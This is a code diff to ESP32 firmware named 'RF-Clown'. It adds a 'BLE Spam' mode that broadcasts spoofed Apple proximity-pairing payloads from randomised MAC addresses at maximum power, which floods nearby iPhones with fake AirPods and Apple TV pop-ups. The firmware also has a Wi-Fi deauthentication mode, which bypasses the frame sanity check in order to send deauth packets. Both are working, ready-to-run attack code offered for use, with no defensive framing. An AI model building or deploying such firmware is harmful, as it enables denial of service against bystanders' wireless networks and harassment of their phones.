@@ -24,6 +24,8 @@ const unsigned long debounceDelay = 200;
 OperationMode current_Mode = WiFi_MODULE;
 volatile Operation current = DEACTIVE_MODE;
 
+BLEAdvertising *pAdvertising;
+
 extern "C" int ieee80211_raw_frame_sanity_check(int32_t, int32_t, int32_t) {
   return 0;
 }
@@ -34,10 +36,12 @@ uint8_t deauthPacket[DEAUTH_PACKET_SIZE] = {
   0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
   0x00, 0x00, 0xF0, 0xFF, 0x02, 0x00
 };
+static bool wifiInit = false;
 
 void initDeauth() {
-  static bool wifiInit = false;
+  deinitBLESpam(); // Ensure BLE Spam is deinitialized before starting Deauth
   if (!wifiInit) {
+    Serial.printf("initDeauth()\n");
     wifi_init_config_t cfg = WIFI_INIT_CONFIG_DEFAULT();
     esp_wifi_init(&cfg);
     esp_wifi_set_mode(WIFI_MODE_STA);
@@ -47,8 +51,8 @@ void initDeauth() {
 }
 
 void deinitDeauth() {
-  static bool wifiInit = false;   // must match initDeauth's flag
   if (wifiInit) {
+    Serial.printf("deinitDeauth()\n");
     esp_wifi_stop();
     esp_wifi_deinit();
     wifiInit = false;
@@ -75,6 +79,119 @@ void broadcastDeauth() {
   }
 }
 
+// Apple proximity pairing payloads (31 bytes each)
+static const uint8_t data_airpods[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x02, 0x20, 0x75,
+  0xaa, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x00, 0x00, 0x00
+};
+
+static const uint8_t data_airpods_pro[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x0e, 0x20, 0x75,
+  0xaa, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x00, 0x00, 0x00
+};
+
+static const uint8_t data_airpods_max[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x0a, 0x20, 0x75,
+  0xaa, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x00, 0x00, 0x00
+};
+
+static const uint8_t data_airpods_gen2[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x0f, 0x20, 0x75,
+  0xaa, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x00, 0x00, 0x00
+};
+
+static const uint8_t data_beats_solo_pro[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x0c, 0x20, 0x75,
+  0xaa, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x00, 0x00, 0x00
+};
+
+static const uint8_t data_apple_tv_setup[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x01, 0x20, 0x75,
+  0xaa, 0x30, 0x01, 0x00, 0x00, 0x45, 0x12, 0x12, 0x12, 0x12,
+  0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x12, 0x00, 0x00, 0x00
+};
+
+struct ApplePayload {
+  const uint8_t* data;
+  size_t len;
+};
+
+static const ApplePayload apple_payloads[] = {
+  {data_airpods, sizeof(data_airpods)},
+  {data_airpods_pro, sizeof(data_airpods_pro)},
+  {data_airpods_max, sizeof(data_airpods_max)},
+  {data_airpods_gen2, sizeof(data_airpods_gen2)},
+  {data_beats_solo_pro, sizeof(data_beats_solo_pro)},
+  {data_apple_tv_setup, sizeof(data_apple_tv_setup)},
+};
+static const int apple_payload_count = sizeof(apple_payloads) / sizeof(apple_payloads[0]);
+static bool bleInit = false;
+
+void initBLESpam() {
+  deinitDeauth();
+  if (!bleInit) {
+    Serial.printf("initBLESpam()\n");
+    BLEDevice::init(getRandomBLEName());
+    BLEServer *pServer = BLEDevice::createServer();
+    pAdvertising = pServer->getAdvertising();
+    esp_ble_tx_power_set(ESP_BLE_PWR_TYPE_ADV, ESP_PWR_LVL_P9);
+    bleInit = true;
+  }
+}
+
+void deinitBLESpam() {
+  if (bleInit) {
+    Serial.printf("deinitBLESpam()\n");
+    BLEDevice::deinit(true);
+    bleInit = false;
+  }
+}
+
+void sendApplePayload() {
+
+  // Random MAC
+  esp_bd_addr_t dummy_addr = {0};
+  for (int i = 0; i < 6; i++) dummy_addr[i] = random(256);
+
+  int idx = random(apple_payload_count);
+  BLEAdvertisementData advData;
+  advData.setFlags(0x06);
+  advData.addData(std::string((char*)apple_payloads[idx].data, apple_payloads[idx].len));
+  
+  pAdvertising->setDeviceAddress(dummy_addr, BLE_ADDR_TYPE_RANDOM);
+  pAdvertising->setAdvertisementData(advData);
+  pAdvertising->start();
+  delay(20);
+  pAdvertising->stop();
+}
+
+const char* getRandomBLEName() {
+  static const char* names[] = {
+    "AirPods Pro",
+    "AirPods Max",
+    "AirPods 3",
+    "Beats Studio",
+    "Apple TV",
+    "Apple Watch",
+    "JBL Flip 6",
+    "Bose QuietComfort",
+    "Sony WH-1000XM5",
+    "Galaxy Buds",
+    "Pixel Buds",
+    "Magic Mouse",
+    "Magic Keyboard",
+    "Tile Tracker",
+    "SmartTag",
+    "Powerbeats Pro"
+  };
+  const int count = sizeof(names) / sizeof(names[0]);
+  return names[random(count)];
+}
 
 
 void IRAM_ATTR handleButton() {
@@ -124,7 +241,7 @@ void initialize_MultiMode() {
 }
 
 void initialize_Radios() {
-  if (current == ACTIVE_MODE) {
+  if (current == ACTIVE_MODE && current_Mode != BLE_SPAM_MODULE) {
     initialize_MultiMode();
   } else if (current == DEACTIVE_MODE) {
     RadioA.powerDown();
@@ -141,7 +258,7 @@ static const uint8_t RADIUS   = 3;
 static const uint8_t DOT_Y    = 64 - 6;
 
 static const char* kMenuLabels[] = {
-  "WiFi", "Video TX", "RC", "BLE", "Bluetooth", "USB Wireless", "Zigbee", "NRF24", "Deauth"
+  "WiFi", "Video TX", "RC", "BLE", "Bluetooth", "USB Wireless", "Zigbee", "NRF24", "Deauth", "BLE Spam"
 };
 static const int kMenuCount = sizeof(kMenuLabels)/sizeof(kMenuLabels[0]);
 
@@ -156,6 +273,7 @@ static int menuIndexFromMode(OperationMode m) {
     case ZIGBEE_MODULE:       return 6;
     case NRF24_MODULE:        return 7;
     case DEAUTH_MODULE:        return 8;
+    case BLE_SPAM_MODULE:     return 9;
     default: return 0;
   }
 }
@@ -170,6 +288,7 @@ static OperationMode modeFromMenuIndex(int idx) {
     case 6: return ZIGBEE_MODULE;
     case 7: return NRF24_MODULE;
     case 8: return DEAUTH_MODULE;
+    case 9: return BLE_SPAM_MODULE;
     default: return WiFi_MODULE;
   }
 }
@@ -228,7 +347,7 @@ static void drawHeaderBar() {
   u8g2.setFont(FONT_SMALL);
   u8g2.setDrawColor(0);
   u8g2.drawStr(PAD, TXT_Y, "RF-Clown");
-  const char* ver = "v2.0.4";
+  const char* ver = "v2.0.5";
   int vw = u8g2.getStrWidth(ver);
   u8g2.drawStr(W - vw - 4, TXT_Y, ver);
   u8g2.setDrawColor(1);
@@ -376,10 +495,10 @@ void menuToggleActive() {
 void checkMode() {
   if (ChangeRequested) {
     ChangeRequested = false;
-    current_Mode = static_cast<OperationMode>((current_Mode == 0) ? 8 : (current_Mode - 1));
+    current_Mode = static_cast<OperationMode>((current_Mode == 0) ? 9 : (current_Mode - 1));
   } else if (ChangeRequested1) {
     ChangeRequested1 = false;
-    current_Mode = static_cast<OperationMode>((current_Mode + 1) % 9);
+    current_Mode = static_cast<OperationMode>((current_Mode + 1) % 10);
   }
 }
 
@@ -419,7 +538,8 @@ void setModeColour(OperationMode mode) {
     case USB_WIRELESS_MODULE: setNeoPixelColour("white");  break;
     case ZIGBEE_MODULE:       setNeoPixelColour("red");    break;
     case NRF24_MODULE:        setNeoPixelColour("orange");   break;
-    case DEAUTH_MODULE:       setNeoPixelColour("brown"); break;
+    case DEAUTH_MODULE:       setNeoPixelColour("pink"); break;
+    case BLE_SPAM_MODULE:     setNeoPixelColour("brown"); break;
     default:                  setNeoPixelColour("null");   break;
   }
 }
@@ -434,12 +554,23 @@ void loop() {
       deinitDeauth();
     }
 
+    if (current_Mode == BLE_SPAM_MODULE) {
+      RadioA.powerDown();
+      RadioB.powerDown();
+      RadioC.powerDown();
+      initBLESpam();
+    }
+
+    if (lastFocus == BLE_SPAM_MODULE) {
+      deinitBLESpam();   // see below
+    }
+
     int fromIdx = menuIndexFromMode(lastFocus);
     int toIdx   = menuIndexFromMode(current_Mode);
     animateToMenu(fromIdx, toIdx);
     lastFocus = current_Mode;
 
-    bool nowActive = (current      == ACTIVE_MODE);
+    bool nowActive = (current == ACTIVE_MODE);
     if (nowActive) {
       setModeColour(current_Mode); // active = color
     } else {
@@ -469,7 +600,12 @@ void loop() {
   if (current == ACTIVE_MODE) {
 
     if (current_Mode == DEAUTH_MODULE) {
-      broadcastDeauth();          // your Deauth function
+      broadcastDeauth();
+      return;
+    }
+
+    if (current_Mode == BLE_SPAM_MODULE) {
+      sendApplePayload();
       return;
     }
 
